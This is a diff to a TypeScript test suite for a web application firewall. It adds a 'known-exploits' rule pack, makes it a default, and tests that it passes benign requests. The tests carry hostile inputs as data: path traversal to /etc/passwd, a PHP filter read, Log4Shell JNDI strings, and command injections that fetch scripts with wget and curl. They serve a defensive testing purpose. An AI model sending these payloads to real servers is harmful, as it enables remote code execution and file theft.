@@ -141,13 +141,43 @@ describe("crawler packs", () => {
     });
 });
 
+describe("known exploits", () => {
+    const at = (facts: { path?: string; query?: string; userAgent?: string }) =>
+        verdict(["known-exploits"], { path: "/", userAgent: BROWSER, ...facts })?.action;
+
+    it.each([
+        "file=../../../../etc/passwd",
+        "file=..%2f..%2f..%2fetc%2fpasswd",
+        "page=php://filter/convert.base64-encode/resource=index",
+        "q=${jndi:ldap://203.0.113.5/a}",
+        "host=127.0.0.1;wget+http://203.0.113.5/x.sh",
+        "x=$(curl+http://203.0.113.5/a)"
+    ])("blocks a query carrying %s", (query) => {
+        expect(at({ query })).toBe("block");
+    });
+
+    it("blocks the holes scanners sweep for, and a payload in the user agent", () => {
+        expect(at({ path: "/_ignition/execute-solution" })).toBe("block");
+        expect(at({ path: "/HNAP1/" })).toBe("block");
+        expect(at({ userAgent: "${jndi:ldap://203.0.113.5/a}" })).toBe("block");
+    });
+
+    it("leaves an ordinary site alone", () => {
+        expect(at({ path: "/manager/texts", query: "next=../settings" })).toBeUndefined();
+        expect(at({ path: "/blog/etc", query: "q=how+to+use+bash+and+wget" })).toBeUndefined();
+        expect(at({ query: "redirect=https%3A%2F%2Fexample.com%2F..%2Fa" })).toBeUndefined();
+        expect(at({ path: "/shop", query: "price=%2410&note=a|b" })).toBeUndefined();
+    });
+});
+
 describe("defaults", () => {
     it("starts an instance on the stack-agnostic packs only", () => {
         expect(instanceDefaultWafPresets()).toEqual([
             "scanners",
             "dotfiles",
             "directory-listing",
-            "admin-panels"
+            "admin-panels",
+            "known-exploits"
         ]);
     });
 
